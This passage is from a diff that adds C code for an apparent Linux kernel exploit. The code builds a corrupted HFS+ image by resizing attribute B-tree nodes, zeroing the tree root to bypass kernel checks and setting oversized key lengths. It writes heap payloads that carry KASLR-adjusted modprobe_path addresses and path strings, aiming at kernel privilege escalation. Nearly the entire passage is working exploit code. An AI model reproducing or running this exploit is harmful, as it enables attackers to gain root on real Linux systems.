+    __be32 data_clump_sz;
+    hfsplus_cnid next_cnid;
+
+    __be32 write_count;
+    __be64 encodings_bmp;
+
+    u32 finder_info[8];
+
+    struct hfsplus_fork_raw alloc_file;
+    struct hfsplus_fork_raw ext_file;
+    struct hfsplus_fork_raw cat_file;
+    struct hfsplus_fork_raw attr_file;
+    struct hfsplus_fork_raw start_file;
+} __packed;
+
+
+/* HFS+ BTree node descriptor */
+struct hfs_bnode_desc {
+    __be32 next;
+    __be32 prev;
+    s8 type;
+    u8 height;
+    __be16 num_recs;
+    u16 reserved;
+} __packed;
+
+/* HFS+ BTree node types */
+#define HFS_NODE_INDEX    0x00    /* An internal (index) node */
+#define HFS_NODE_HEADER    0x01    /* The tree header node (node 0) */
+#define HFS_NODE_MAP    0x02    /* Holds part of the bitmap of used nodes */
+#define HFS_NODE_LEAF    0xFF    /* A leaf (ndNHeight==1) node */
+
+/* HFS+ BTree header */
+struct hfs_btree_header_rec {
+    __be16 depth;
+    __be32 root;
+    __be32 leaf_count;
+    __be32 leaf_head;
+    __be32 leaf_tail;
+    __be16 node_size;
+    __be16 max_key_len;
+    __be32 node_count;
+    __be32 free_nodes;
+    u16 reserved1;
+    __be32 clump_size;
+    u8 btree_type;
+    u8 key_type;
+    __be32 attributes;
+    u32 reserved3[16];
+} __packed;
+
+#define HFS_TREE_BIGKEYS    2
+#define HFS_TREE_VARIDXKEYS    4
+
+
+/* Gzipped vanilla HFS+ that we are going to corrupt */
+unsigned char vanilla_hfs_bin[] = {
+  0x1f, 0x8b, 0x08, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x03, 0x5d, 0x90,
+  0x79, 0x54, 0x12, 0x06, 0x00, 0xc6, 0xc1, 0xca, 0xb9, 0xe9, 0x6c, 0x79,
+  0x65, 0xb4, 0xe4, 0xe5, 0xc9, 0x4c, 0xd3, 0xcc, 0x7c, 0x6a, 0xa5, 0x5b,
+  0x4c, 0x4b, 0x9c, 0x4f, 0x53, 0xf7, 0x3c, 0x40, 0xb7, 0x28, 0x73, 0xa4,
+  0x50, 0x1e, 0x80, 0x07, 0x1e, 0xaf, 0x56, 0x21, 0x4d, 0xe9, 0x52, 0xd3,
+  0x54, 0x40, 0x43, 0x49, 0xc4, 0x32, 0x52, 0x1a, 0x82, 0x69, 0x86, 0x28,
+  0x1e, 0x25, 0x79, 0x2b, 0xa0, 0x79, 0xe0, 0x81, 0x52, 0x98, 0x47, 0x5e,
+  0xec, 0xad, 0xf7, 0xb6, 0xb4, 0xef, 0xdf, 0xdf, 0x1f, 0xdf, 0xef, 0xfb,
+  0xc0, 0x37, 0xb4, 0x00, 0x9f, 0xb2, 0x6d, 0x76, 0x08, 0xee, 0x17, 0x88,
+  0x05, 0x08, 0xdf, 0x67, 0x3e, 0x95, 0x18, 0xdb, 0xfd, 0x40, 0x32, 0x22,
+  0xfe, 0x05, 0x31, 0xb8, 0x36, 0x40, 0xb5, 0x1f, 0x8e, 0xa0, 0x82, 0x74,
+  0xaa, 0xf3, 0x03, 0xdf, 0x35, 0x69, 0xdd, 0x45, 0x12, 0x21, 0xa6, 0x15,
+  0x1a, 0x97, 0xd3, 0xf5, 0xa4, 0xb8, 0x67, 0xf7, 0x46, 0xfe, 0xdc, 0x4e,
+  0x32, 0xa5, 0x69, 0x19, 0x13, 0x2b, 0x5f, 0x58, 0xfb, 0x73, 0x4d, 0x8d,
+  0xf5, 0x68, 0x5a, 0x2f, 0xc6, 0x40, 0xa0, 0xa5, 0xc1, 0x58, 0xa6, 0xe4,
+  0x9c, 0x90, 0x53, 0x74, 0xa1, 0xcc, 0xe5, 0xcd, 0x87, 0xf5, 0x63, 0x85,
+  0x79, 0x71, 0x13, 0x6d, 0x4b, 0x05, 0x72, 0xd9, 0x5a, 0x99, 0xc9, 0xed,
+  0x53, 0xe2, 0xcb, 0x4d, 0xd1, 0x7a, 0x7c, 0x85, 0x92, 0x2f, 0x88, 0x84,
+  0x53, 0xd5, 0x4d, 0xdf, 0x16, 0xb9, 0xd5, 0xd5, 0x6a, 0x68, 0xa4, 0xd0,
+  0xd9, 0x1a, 0x7c, 0x3c, 0x29, 0xf4, 0x82, 0x12, 0x13, 0x3e, 0x72, 0xec,
+  0xa7, 0xa1, 0xbe, 0x61, 0x4a, 0xb6, 0x92, 0xe7, 0x42, 0x85, 0xe1, 0xd2,
+  0x72, 0x86, 0x18, 0x8e, 0x96, 0x6d, 0xa9, 0x39, 0x27, 0x5f, 0x1d, 0x95,
+  0x5b, 0x16, 0xd8, 0x9b, 0x18, 0xc0, 0x15, 0x41, 0x16, 0x0a, 0x29, 0x07,
+  0x62, 0xd9, 0x1c, 0x37, 0xed, 0xd8, 0x92, 0x70, 0x80, 0xae, 0x88, 0x6d,
+  0x23, 0x8a, 0xc5, 0x76, 0x07, 0x9d, 0x88, 0x67, 0xd1, 0xac, 0x39, 0xe7,
+  0x3e, 0x6b, 0x7a, 0x46, 0x71, 0xdd, 0xf4, 0x75, 0x9f, 0xa8, 0x01, 0x5f,
+  0xf8, 0x75, 0xc8, 0x04, 0xa5, 0x35, 0x24, 0xad, 0xaa, 0x8f, 0xcd, 0xc0,
+  0x35, 0x9f, 0xf1, 0x11, 0xc3, 0x42, 0x56, 0x48, 0xe3, 0x2e, 0x74, 0xaf,
+  0x22, 0x18, 0x96, 0x55, 0x3e, 0xbd, 0xbb, 0x77, 0xdb, 0x0e, 0x9a, 0xc9,
+  0xfc, 0x00, 0x39, 0x37, 0x9b, 0xbc, 0xef, 0x9b, 0xc3, 0x5e, 0xf9, 0x6a,
+  0xe7, 0x28, 0x41, 0x7b, 0x17, 0x07, 0xa7, 0x83, 0xc2, 0xec, 0x8e, 0x7e,
+  0x1e, 0x33, 0x8e, 0xae, 0xad, 0x69, 0x60, 0xde, 0xc8, 0x4d, 0x65, 0x8b,
+  0xce, 0x77, 0x06, 0xdf, 0x3a, 0x15, 0x30, 0x35, 0x7e, 0x6c, 0xaa, 0xa2,
+  0x89, 0xfa, 0xb8, 0xc3, 0xf7, 0x10, 0xdc, 0x5c, 0x0f, 0x75, 0x9c, 0x19,
+  0x24, 0x5f, 0x5d, 0x76, 0x2f, 0x94, 0x82, 0x56, 0x5e, 0xf3, 0xf0, 0xa5,
+  0xc9, 0x9e, 0xc9, 0x09, 0xb4, 0xd5, 0x9a, 0x69, 0xaf, 0x57, 0x17, 0x3d,
+  0xf2, 0xe3, 0x11, 0xb0, 0xcc, 0x9b, 0xee, 0xc1, 0x83, 0xb5, 0x7e, 0xdb,
+  0x87, 0xd5, 0xe6, 0xb1, 0x90, 0x94, 0x96, 0x01, 0x61, 0xdc, 0xce, 0x45,
+  0x6b, 0xe8, 0xac, 0xa4, 0x92, 0xd1, 0x03, 0x6e, 0xce, 0x1b, 0xe9, 0x63,
+  0x66, 0x55, 0xcb, 0xe2, 0x46, 0x33, 0x08, 0x58, 0x65, 0xf3, 0x6e, 0xdf,
+  0x44, 0xbe, 0xf5, 0x3e, 0x02, 0xce, 0xd2, 0x65, 0x10, 0x7b, 0xa6, 0xb4,
+  0xd5, 0xa9, 0x3d, 0x2c, 0x57, 0xb9, 0x4a, 0x9e, 0xab, 0x42, 0xc7, 0x42,
+  0xf0, 0x1b, 0x8c, 0xa8, 0xd0, 0x55, 0x5d, 0x72, 0x85, 0x59, 0xeb, 0x53,
+  0xbb, 0xf6, 0x29, 0x54, 0x05, 0x98, 0x51, 0x11, 0xed, 0xff, 0xb1, 0x74,
+  0x95, 0x1e, 0xa4, 0x09, 0x26, 0x0f, 0x3a, 0x2b, 0x45, 0xa5, 0x2f, 0x44,
+  0xe5, 0xac, 0xe3, 0x42, 0xca, 0x58, 0xf9, 0x62, 0xb8, 0xae, 0xb2, 0xf2,
+  0x92, 0xcd, 0x51, 0xfd, 0x65, 0x86, 0x40, 0x21, 0xf0, 0xb6, 0xb3, 0x38,
+  0xc9, 0xe8, 0x69, 0x81, 0x46, 0x37, 0x56, 0x23, 0x69, 0x75, 0x26, 0x80,
+  0xff, 0x52, 0xff, 0xdb, 0xcf, 0x84, 0xa5, 0x7e, 0x9f, 0x99, 0x59, 0x65,
+  0x9a, 0x83, 0x8b, 0xff, 0x7d, 0x87, 0xce, 0x97, 0xdd, 0xa3, 0x7e, 0x37,
+  0xab, 0xaa, 0xba, 0x96, 0x2e, 0x3d, 0x9f, 0xcc, 0x9e, 0x62, 0xfa, 0xf2,
+  0x6b, 0xe0, 0x8e, 0x98, 0xb7, 0x0c, 0x0b, 0x4d, 0xd1, 0x7b, 0xa5, 0xa8,
+  0xb0, 0x92, 0x05, 0x92, 0xe7, 0x5f, 0x4a, 0x46, 0xe7, 0x36, 0xb0, 0x25,
+  0xa7, 0xfb, 0xcd, 0x42, 0xd9, 0xf2, 0xb9, 0x0f, 0xfd, 0x79, 0xcf, 0xdc,
+  0x47, 0xe6, 0xaf, 0xac, 0x62, 0x16, 0x32, 0xb3, 0xb0, 0xc4, 0x14, 0x3e,
+  0xab, 0x83, 0xe6, 0xe7, 0xe6, 0x35, 0xb9, 0x53, 0xe3, 0x53, 0x81, 0x1a,
+  0x31, 0x2a, 0x19, 0x7e, 0x59, 0x93, 0x45, 0xf1, 0xc6, 0x5b, 0x2c, 0xd9,
+  0xe6, 0x66, 0x56, 0xaa, 0x96, 0x55, 0x53, 0x9d, 0xa9, 0x42, 0xbf, 0x4c,
+  0xf9, 0x5a, 0x03, 0xa8, 0x44, 0xce, 0x31, 0x33, 0x0c, 0x0f, 0xd3, 0xce,
+  0x3f, 0x71, 0x1b, 0xb9, 0xde, 0x08, 0x5e, 0x2e, 0x4f, 0x2e, 0xaf, 0xab,
+  0x06, 0x3b, 0x84, 0xc6, 0xc9, 0x25, 0x0d, 0x56, 0xb4, 0xaf, 0x17, 0x32,
+  0x3c, 0x44, 0xb4, 0x1d, 0xa2, 0x86, 0xac, 0x96, 0x09, 0x4c, 0xc0, 0x62,
+  0x38, 0x66, 0xe6, 0x83, 0xd8, 0xd1, 0xd5, 0xf7, 0x61, 0x08, 0xcf, 0x2a,
+  0x30, 0xc9, 0x33, 0xd1, 0xb9, 0x83, 0xde, 0x5d, 0xc9, 0xe5, 0xed, 0xc7,
+  0xce, 0x94, 0x8c, 0xc1, 0xfd, 0xe9, 0xeb, 0x57, 0xcd, 0xfa, 0xe1, 0x84,
+  0xe8, 0xf3, 0xf8, 0xc8, 0x6e, 0x43, 0xa9, 0x5b, 0x71, 0x78, 0xa2, 0x78,
+  0x23, 0x18, 0x7a, 0x45, 0x56, 0x26, 0x9d, 0x5e, 0x53, 0x3d, 0xd1, 0x65,
+  0xee, 0x5d, 0x07, 0x0a, 0xad, 0xf5, 0x53, 0x21, 0xf9, 0x77, 0xcc, 0x29,
+  0x7b, 0x82, 0x10, 0x01, 0x46, 0xaa, 0x5f, 0x17, 0x2e, 0x93, 0x22, 0xe6,
+  0xc2, 0x54, 0x54, 0x5d, 0x75, 0xe4, 0x1c, 0xa9, 0xc8, 0x27, 0xc7, 0xdb,
+  0x9d, 0xc7, 0x78, 0xe8, 0x4f, 0x40, 0x0c, 0xf7, 0xca, 0x10, 0xc3, 0x31,
+  0xd8, 0xc4, 0x45, 0x25, 0xdc, 0xf6, 0x4a, 0x75, 0xbb, 0xa7, 0xd5, 0xbc,
+  0xc3, 0xd8, 0xfe, 0xb2, 0xb4, 0x99, 0xd6, 0x67, 0xf8, 0xba, 0x47, 0x1b,
+  0xbd, 0x87, 0x4c, 0x3b, 0x8f, 0xec, 0xe5, 0x74, 0xb1, 0x77, 0xf1, 0x83,
+  0x6a, 0x23, 0x1f, 0xe0, 0xb0, 0xd2, 0xae, 0x5f, 0x0c, 0x57, 0x94, 0x9f,
+  0xe6, 0xa6, 0xa7, 0x41, 0x63, 0x8a, 0x82, 0xa3, 0xed, 0x09, 0x23, 0x0f,
+  0x5a, 0x6e, 0xd1, 0x23, 0x80, 0xff, 0xff, 0x0c, 0x48, 0x57, 0x73, 0xf5,
+  0x0e, 0x07, 0x64, 0x60, 0x0c, 0xed, 0xa9, 0x8f, 0x6f, 0x18, 0xb9, 0x6a,
+  0x7e, 0x26, 0x80, 0xc9, 0x76, 0x7b, 0x9b, 0x7a, 0x04, 0x67, 0x87, 0x1f,
+  0x2a, 0xca, 0xe2, 0x84, 0x70, 0x13, 0x00, 0xf0, 0x43, 0x38, 0x08, 0xb2,
+  0x18, 0x0d, 0x7c, 0x5b, 0x9d, 0x6a, 0x94, 0x77, 0xa2, 0x77, 0x0b, 0x1a,
+  0x27, 0x09, 0x34, 0x1b, 0xe1, 0x00, 0x2b, 0x9f, 0x2c, 0x1b, 0x9f, 0x49,
+  0xe3, 0x4d, 0x84, 0xca, 0xf9, 0xb7, 0x68, 0xee, 0xf7, 0x74, 0xe0, 0xd5,
+  0xb0, 0xa7, 0xaf, 0x0f, 0x6d, 0x22, 0x3f, 0x5e, 0xbc, 0x76, 0x06, 0x38,
+  0xc1, 0xb5, 0x4d, 0x87, 0xc1, 0x0f, 0xec, 0xfa, 0x42, 0x81, 0x3b, 0x9e,
+  0x74, 0x17, 0xa3, 0xfd, 0xdd, 0xa3, 0x05, 0x76, 0xb3, 0x01, 0x77, 0x0b,
+  0xb2, 0x0d, 0xb2, 0x71, 0x32, 0x96, 0x6a, 0x38, 0xa3, 0x62, 0xcf, 0xa1,
+  0xbe, 0xd0, 0xcb, 0xbe, 0x97, 0x07, 0x8b, 0xff, 0x6a, 0x9b, 0x0e, 0x44,
+  0x51, 0x7c, 0x35, 0x6b, 0xd3, 0x58, 0x40, 0xd2, 0x61, 0x1d, 0x6d, 0xfb,
+  0x5e, 0x34, 0x30, 0x70, 0x20, 0x34, 0xe3, 0x0b, 0x85, 0x1e, 0xdb, 0xde,
+  0x92, 0x78, 0x78, 0x7a, 0x02, 0x8b, 0xe2, 0x51, 0xfa, 0xfa, 0xc8, 0x16,
+  0xf4, 0x37, 0xb2, 0xaa, 0xe1, 0x9d, 0x51, 0xbd, 0xd7, 0x1d, 0x33, 0x6f,
+  0xfd, 0xad, 0x7a, 0xb3, 0xd2, 0x12, 0x6e, 0xfc, 0xfc, 0x69, 0x33, 0x9e,
+  0xc7, 0x82, 0xc3, 0x59, 0xe8, 0x28, 0x4f, 0xfb, 0x63, 0xa2, 0xe7, 0x5e,
+  0x12, 0x12, 0x59, 0xe1, 0x7a, 0x72, 0xcf, 0xd1, 0x02, 0xb7, 0xee, 0x48,
+  0x10, 0x5a, 0x25, 0x25, 0xeb, 0xeb, 0x36, 0x0d, 0x3a, 0x2a, 0x16, 0x7a,
+  0x56, 0x0c, 0xc8, 0x06, 0x9f, 0x6d, 0xea, 0x65, 0xaa, 0x89, 0xd1, 0xb5,
+  0x2a, 0x49, 0x0e, 0x1d, 0xd8, 0x8a, 0x4c, 0x83, 0xa1, 0x96, 0xb2, 0x9d,
+  0x2e, 0xd6, 0xc9, 0x1c, 0xa1, 0x85, 0x7a, 0x04, 0xe9, 0x93, 0x52, 0x3c,
+  0xc2, 0xcb, 0xf3, 0x0f, 0x7e, 0x12, 0x2e, 0x6e, 0x88, 0xbe, 0xd1, 0x13,
+  0x88, 0x22, 0x42, 0x6b, 0x63, 0x98, 0xae, 0x02, 0xb4, 0x02, 0x5c, 0x78,
+  0x04, 0x5b, 0x74, 0x70, 0xd0, 0x97, 0xb0, 0x7e, 0x2d, 0x45, 0xc0, 0xcd,
+  0x30, 0xbc, 0x5e, 0xce, 0x7d, 0xf3, 0x96, 0x45, 0xf8, 0xfe, 0xbe, 0x5b,
+  0xc2, 0x86, 0x53, 0x0b, 0xe5, 0x61, 0x41, 0xa2, 0x8c, 0xae, 0x06, 0x02,
+  0xfe, 0x01, 0x5a, 0x8c, 0xfd, 0x33, 0x35, 0x05, 0x00, 0x00
+};
+unsigned int vanilla_hfs_bin_len = 1258;
+
+
+/* HFS+ epoch starts on January 1, 1904 */
+#define HFSPLUS_EPOCH_DIFF 2082844800 /* Difference between HFS+ and Unix epoch in seconds (1904-1970) */
+
+/* Function to convert HFS+ timestamp to Unix timestamp and then to a human-readable date */
+void hfsplus_to_date(unsigned int hfsplus_timestamp)
+{
+    /* Convert HFS+ timestamp to Unix timestamp */
+    time_t unix_timestamp = hfsplus_timestamp - HFSPLUS_EPOCH_DIFF;
+
+    /* Convert the Unix timestamp to local time */
+    struct tm *tm_info = localtime(&unix_timestamp);
+
+    if (tm_info == NULL) {
+        printf("Failed to convert timestamp\n");
+        return;
+    }
+
+    /* Output the formatted date */
+    char buffer[80];
+
+    strftime(buffer, sizeof(buffer), "%Y-%m-%d %H:%M:%S", tm_info);
+    printf("%s\n", buffer);
+}
+
+void parse_tree(struct hfs_btree_header_rec *tree)
+{
+    struct hfs_bnode_desc *header_node = (struct hfs_bnode_desc *)((void *)tree - sizeof(struct hfs_bnode_desc));
+
+    printf("\tHeader node next: 0x%x\n", be32toh(header_node->next));
+    printf("\tHeader node prev: 0x%x\n", be32toh(header_node->prev));
+    printf("\tHeader node type: ");
+    if (header_node->type == HFS_NODE_HEADER)
+        printf("HFS_NODE_HEADER\n");
+    else
+        printf("0x%x\n", header_node->type);
+
+    printf("\tHeader node number of records: 0x%x\n", be16toh(header_node->num_recs));
+
+    printf("\tDepth: 0x%x\n", be16toh(tree->depth));
+    printf("\tRoot: 0x%x\n", be32toh(tree->root));
+    printf("\tNode size: 0x%x\n", be16toh(tree->node_size));
+    printf("\tMax key length: 0x%x\n", be16toh(tree->max_key_len));
+    printf("\tNode count: 0x%x\n", be32toh(tree->node_count));
+    printf("\tAttributes:\n");
+    if (be32toh(tree->attributes) & HFS_TREE_BIGKEYS)
+        printf("\t\tHFS_TREE_BIGKEYS\n");
+    if (be32toh(tree->attributes) & HFS_TREE_VARIDXKEYS)
+        printf("\t\tHFS_TREE_VARIDXKEYS\n");
+}
+
+
+void parse_volume(const unsigned char *hfs_buffer, size_t len)
+{
+    struct hfsplus_vh *hfs_vh = (struct hfsplus_vh *)(hfs_buffer+0x400);
+
+    printf("[+] Basic information about hfs+ volume\n");
+    printf("\tSignature: 0x%x\n", be16toh(hfs_vh->signature));
+    printf("\tVersion: 0x%x\n", be16toh(hfs_vh->version));
+    printf("\tCreation date: ");
+    hfsplus_to_date(be32toh(hfs_vh->create_date));
+    printf("\tBlock size: 0x%x\n", be32toh(hfs_vh->blocksize));
+    printf("\tTotal blocks: 0x%x\n", be32toh(hfs_vh->total_blocks));
+    printf("\tNext cnid: 0x%x\n", be32toh(hfs_vh->next_cnid));
+
+
+    printf("[+] Checking catalog and attribute btrees\n");
+    printf("\tCatalog start block: 0x%x\n", be32toh(hfs_vh->cat_file.extents->start_block));
+    printf("\tCatalog block count: 0x%x\n", be32toh(hfs_vh->cat_file.extents->block_count));
+
+    printf("\tAttribute start block: 0x%x\n", be32toh(hfs_vh->attr_file.extents->start_block));
+    printf("\tAttrbiute block count: 0x%x\n", be32toh(hfs_vh->attr_file.extents->block_count));
+
+    size_t blocksize = be32toh(hfs_vh->blocksize);
+
+    size_t cat_tree_start_address = be32toh(hfs_vh->attr_file.extents->start_block) * blocksize;
+
+    cat_tree_start_address += sizeof(struct hfs_bnode_desc);
+    struct hfs_btree_header_rec *cat_tree = (struct hfs_btree_header_rec *)(hfs_buffer+cat_tree_start_address);
+
+
+    size_t attr_tree_start_address = be32toh(hfs_vh->attr_file.extents->start_block) * blocksize;
+
+    attr_tree_start_address += sizeof(struct hfs_bnode_desc);
+    struct hfs_btree_header_rec *attr_tree = (struct hfs_btree_header_rec *)(hfs_buffer+attr_tree_start_address);
+
+
+    printf("[+] Parsing basic stuff about catalog file\n");
+    parse_tree(cat_tree);
+
+    printf("[+] Parsing basic stuff about attribute file\n");
+    parse_tree(attr_tree);
+
+}
+
+
+void resize_nodes(unsigned char *hfs_buffer, size_t len)
+{
+    uint8_t footer_node[] = {
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x77, 0x00,
+    0x76, 0x00, 0x75, 0x00, 0x74, 0x42, 0x00, 0x0e
+    };
+
+    struct hfsplus_vh *hfs_vh = (struct hfsplus_vh *)(hfs_buffer+0x400);
+    size_t blocksize = be32toh(hfs_vh->blocksize);
+    size_t attr_tree_start_address_base = be32toh(hfs_vh->attr_file.extents->start_block) * blocksize;
+    size_t attr_tree_start_address = attr_tree_start_address_base + sizeof(struct hfs_bnode_desc);
+    struct hfs_btree_header_rec *attr_tree = (struct hfs_btree_header_rec *)(hfs_buffer+attr_tree_start_address);
+
+    printf("[+] Resizing attribute tree nodes to make same space for machinery\n");
+    printf("\tNode size: 0x%x\n", be16toh(attr_tree->node_size));
+
+    /* Let's have a bigger node size so we can fit our payloads nicely */
+    attr_tree->node_size = htobe16(0x8000);
+
+    printf("\tNode size (corrupted): 0x%x\n", be16toh(attr_tree->node_size));
+
+    /* The node footer has to go to the new place */
+    unsigned char *dest_address = hfs_buffer + attr_tree_start_address_base + (0x8000-0x10);
+    unsigned char *src_address = hfs_buffer + attr_tree_start_address_base + (0x2000-0x10);
+
+    printf("\tOriginal footer at: 0x%lx\n", (unsigned long)src_address);
+    printf("\tNew footer at: 0x%lx\n", (unsigned long)dest_address);
+
+    printf("\tOriginal footer at (relative): 0x%lx\n", (unsigned long)src_address - (unsigned long)hfs_buffer);
+    printf("\tNew footer at (relative): 0x%lx\n", (unsigned long)dest_address - (unsigned long)hfs_buffer);
+
+    memcpy(dest_address, src_address, 0x10);
+
+    /* The target node footer is given by us */
+    unsigned char *dest_address_node = hfs_buffer + attr_tree_start_address_base + (2 * 0x8000 - 0x10);
+
+    memcpy(dest_address_node, &footer_node, 0x10);
+
+
+    /* The node footer has to go to the new place */
+    unsigned char *src_address_data = hfs_buffer + attr_tree_start_address_base + 0x2000;
+    unsigned char *dest_address_data = hfs_buffer + attr_tree_start_address_base + 0x8000;
+
+    printf("\tOriginal attribute records at: 0x%lx\n", (unsigned long)src_address_data);
+    printf("\tNew attribute records at: 0x%lx\n", (unsigned long)dest_address_data);
+
+    memcpy(dest_address_data, src_address_data, 0x200);
+}
+
+void remove_root(unsigned char *hfs_buffer, size_t len)
+{
+    struct hfsplus_vh *hfs_vh = (struct hfsplus_vh *)(hfs_buffer+0x400);
+    size_t blocksize = be32toh(hfs_vh->blocksize);
+    size_t attr_tree_start_address_base = be32toh(hfs_vh->attr_file.extents->start_block) * blocksize;
+    size_t attr_tree_start_address = attr_tree_start_address_base + sizeof(struct hfs_bnode_desc);
+    struct hfs_btree_header_rec *attr_tree = (struct hfs_btree_header_rec *)(hfs_buffer+attr_tree_start_address);
+
+    printf("[+] Removing root to bypass hfs_brec_find checks\n");
+
+    printf("\tRoot: 0x%x\n", be32toh(attr_tree->root));
+
+    /* Let's zero out the root to bypass checks */
+    attr_tree->root = htobe32(0x0);
+
+    printf("\tRoot (corrupted): 0x%x\n", be16toh(attr_tree->root));
+}
+
+
+void corrupt_key_len(unsigned char *hfs_buffer, size_t len, uint16_t new_length)
+{
+    struct hfsplus_vh *hfs_vh = (struct hfsplus_vh *)(hfs_buffer+0x400);
+    size_t blocksize = be32toh(hfs_vh->blocksize);
+    size_t attr_tree_start_address_base = be32toh(hfs_vh->attr_file.extents->start_block) * blocksize;
+    size_t attr_tree_start_address = attr_tree_start_address_base + sizeof(struct hfs_bnode_desc);
+    struct hfs_btree_header_rec *attr_tree = (struct hfs_btree_header_rec *)(hfs_buffer+attr_tree_start_address);
+    unsigned char *address_node = hfs_buffer + attr_tree_start_address_base + 0x8000;
+
+    printf("[+] Corrupting HFS attribute record key length\n");
+
+    struct hfs_bnode_desc *first_node = (struct hfs_bnode_desc *)address_node;
+
+    printf("\tNode next: 0x%x\n", be32toh(first_node->next));
+    printf("\tNode prev: 0x%x\n", be32toh(first_node->prev));
+    printf("\tNode type: ");
+    if (first_node->type == HFS_NODE_HEADER)
+        printf("HFS_NODE_HEADER\n");
+    else
+        printf("0x%x\n", first_node->type);
+
+    printf("\tNode number of records: 0x%x\n", be16toh(first_node->num_recs));
+
+    struct hfsplus_attr_key *first_key = (struct hfsplus_attr_key *)(address_node + sizeof(struct hfs_bnode_desc));
+
+    printf("\tKey length (current): 0x%x\n", be16toh(first_key->key_len));
+    first_key->key_len = htobe16(new_length);
+
+    printf("\tKey length (corrupted): 0x%x\n", be16toh(first_key->key_len));
+}
+
+
+void write_payload(unsigned char *hfs_buffer, size_t len, uint8_t *payload, uint16_t payload_length)
+{
+    struct hfsplus_vh *hfs_vh = (struct hfsplus_vh *)(hfs_buffer+0x400);
+    size_t blocksize = be32toh(hfs_vh->blocksize);
+    size_t attr_tree_start_address_base = be32toh(hfs_vh->attr_file.extents->start_block) * blocksize;
+    size_t attr_tree_start_address = attr_tree_start_address_base + sizeof(struct hfs_bnode_desc);
+    struct hfs_btree_header_rec *attr_tree = (struct hfs_btree_header_rec *)(hfs_buffer+attr_tree_start_address);
+    unsigned char *address_node = hfs_buffer + attr_tree_start_address_base + 0x8000;
+    struct hfsplus_attr_key *first_key = (struct hfsplus_attr_key *)(address_node + sizeof(struct hfs_bnode_desc));
+
+    printf("[+] Writing kmalloc-1k payload\n");
+
+    /* Make some 'A' padding */
+    memset((void *)first_key + 0xd7, 0x41, 4*0x400);
+
+    uint8_t *address = (uint8_t *)(address_node + sizeof(struct hfs_bnode_desc) + 0x400);
+
+    memcpy(address, payload, payload_length);
+}
+
+void hack_hfs_keyring(unsigned char *hfs_buffer, size_t len, uint64_t dummy)
+{
+    /* Let's check some basic information about our volume */
+    parse_volume(hfs_buffer, len);
+
+    /* First, we hack the attribute B-tree a little bit */
+    resize_nodes(hfs_buffer, len);
+
+    /* Remove root */
+    remove_root(hfs_buffer, len);
+
+    /* Corrupt key length */
+    corrupt_key_len(hfs_buffer, len, 0x418 - 2);
+
+    uint8_t payload[24] = {
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+    0xff, 0xff, 0x53, 0x53, 0x53, 0x53, 0x53, 0x53
+    };
+
+    uint16_t payload_len = sizeof(payload);
+
+    /* Write kmalloc-1k payload */
+    write_payload(hfs_buffer, len, payload, payload_len);
+}
+
+void hack_hfs_modprobe_one(unsigned char *hfs_buffer, size_t len, uint64_t kaslr_base)
+{
+    /* Let's check some basic information about our volume */
+    parse_volume(hfs_buffer, len);
+
+    /* First, we hack the attribute B-tree a little bit */
+    resize_nodes(hfs_buffer, len);
+
+    /* Remove root */
+    remove_root(hfs_buffer, len);
+
+    /* Corrupt key length */
+    /* -2 of what you want because fs/hfsplus/bnode.c#L66*/
+    corrupt_key_len(hfs_buffer, len, 0x410 - 2);
+
+/*
+    uint8_t payload[24] = {
+    0x3c, 0xf6, 0xb3, 0x82, 0xff, 0xff, 0xff, 0xff,
+    0x2f, 0x62, 0x67, 0x70, 0x81, 0x88, 0xff, 0xff, 
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00
+    };
+*/
+
+/*00000000: 38f6 b382 ffff ffff 2f74 6d70 8188 ffff  8......./tmp....                                                                                          │*/
+    uint8_t payload[16] = {
+    0x38, 0xf6, 0xb3, 0x82, 0xff, 0xff, 0xff, 0xff,
+    0x2f, 0x74, 0x6d, 0x70, 0x81, 0x88, 0xff, 0xff
+    };
+
+    if (kaslr_base) {
+// (gdb) set *(long*)(0xffff8881019be000) = 0xffffffff82b3f638                                                                                                  
+// (gdb) set *(long*)(0xffff8881019be008) = 0xffff8881706d742f   
+/*
+#define MODPROBE_ADDR_ONE 0xffffffff82b3f638
+#define MODPROBE_ADDE_TWO 0xffffffff82b3f63c
+
+#define KERNEL_BASE 0xffffffff81000000
+*/
+
+        printf("[+] Fixing up first payload with kaslr base: %lx\n", kaslr_base);
+        uint64_t target = MODPROBE_ADDR_ONE - KERNEL_BASE + kaslr_base;
+        for (int i = 0; i < 8; i++) {
+            payload[i] = (uint8_t)((target >> (8 * i)) & 0xFF);
+        }
+    }
+
+
+    uint16_t payload_len = sizeof(payload);
+
+    /* Write kmalloc-1k payload */
+    write_payload(hfs_buffer, len, payload, payload_len);
+}
+
+void hack_hfs_modprobe_two(unsigned char *hfs_buffer, size_t len, uint64_t kaslr_base)
+{
+    /* Let's check some basic information about our volume */
+    parse_volume(hfs_buffer, len);
+
+    /* First, we hack the attribute B-tree a little bit */
+    resize_nodes(hfs_buffer, len);
+
+    /* Remove root */
+    remove_root(hfs_buffer, len);
+
+    /* Corrupt key length */
+    /* -2 of what you want because fs/hfsplus/bnode.c#L66*/
+    corrupt_key_len(hfs_buffer, len, 0x410 - 2);
+
+/*00000000: 3cf6 b382 ffff ffff 2f62 6770 8188 ffff  <......./bgp....         */
+
+    uint8_t payload[16] = {
+    0x3c, 0xf6, 0xb3, 0x82, 0xff, 0xff, 0xff, 0xff,
+    0x2f, 0x62, 0x67, 0x70, 0x81, 0x88, 0xff, 0xff
+    };
+
+    if (kaslr_base) {
+// (gdb) set *(long*)(0xffff8881019be000) = 0xffffffff82b3f638                                                                                                  
+// (gdb) set *(long*)(0xffff8881019be008) = 0xffff8881706d742f   
+/*
+#define MODPROBE_ADDR_ONE 0xffffffff82b3f638
+#define MODPROBE_ADDE_TWO 0xffffffff82b3f63c
+
+#define KERNEL_BASE 0xffffffff81000000
+*/
+
+        printf("[+] Fixing up first payload with kaslr base: %lx\n", kaslr_base);
+        uint64_t target = MODPROBE_ADDR_TWO - KERNEL_BASE + kaslr_base;
+        for (int i = 0; i < 8; i++) {
+            payload[i] = (uint8_t)((target >> (8 * i)) & 0xFF);
+        }
+    }
+
+
+    uint16_t payload_len = sizeof(payload);
+
+    /* Write kmalloc-1k payload */
+    write_payload(hfs_buffer, len, payload, payload_len);
+}
+
